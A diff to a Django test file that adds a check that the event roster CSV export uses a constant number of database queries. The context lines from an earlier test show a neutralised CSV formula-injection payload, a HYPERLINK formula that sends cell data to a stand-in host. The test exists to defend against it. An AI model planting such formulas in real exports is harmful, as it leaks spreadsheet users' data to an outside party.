@@ -574,3 +574,25 @@ def test_the_roster_csv_does_not_let_a_cell_run_as_a_formula():
     assert '\'=HYPERLINK("https://x.example/?"&A2,"open") X' in cells
     assert "'+1 bring the key" in cells
     assert not any(cell[:1] in "=+-@" for cell in cells if cell)
+
+
+def test_the_roster_csv_costs_the_same_queries_however_many_signed_up():
+    """FR-85: the export reads everyone's credentials at once, as the roster page does, rather
+    than once per person per requirement; over a network to the database that is the difference."""
+    from django.db import connection
+    from django.test.utils import CaptureQueriesContext
+
+    now = timezone.now()
+    cap = _user("capq@example.org", "officer")
+    counts = []
+    for n in (2, 6):
+        e, slots = _event(now + timedelta(days=3 + n), captain=cap)
+        for i in range(n):
+            u = _user(f"q{n}-{i}@example.org", first_name="Q", last_name=f"P{i}")
+            SignUp.objects.create(slot=slots[0], user=u, role="observer")
+        c = Client()
+        c.force_login(cap)
+        with CaptureQueriesContext(connection) as ctx:
+            assert c.get(f"/events/{e.pk}/roster.csv").status_code == 200
+        counts.append(len(ctx))
+    assert counts[0] == counts[1], counts
